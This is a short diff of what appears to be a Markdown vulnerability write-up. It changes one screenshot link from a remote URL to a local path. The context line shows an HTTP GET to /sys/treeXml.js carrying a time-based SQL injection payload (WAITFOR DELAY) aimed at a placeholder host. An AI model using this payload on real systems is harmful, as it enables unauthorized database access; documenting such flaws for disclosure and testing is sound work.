@@ -15,4 +15,4 @@ GET /sys/treeXml.js%70?menuName=1';WAITFOR+DELAY+'0:0:5'--&type=function HTTP/1.
 Host: your-ip
 ```
 
-![image-20240605095623810](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406050956915.png)
+![image-20240605095623810](images/SPhGP202406050956915.png)
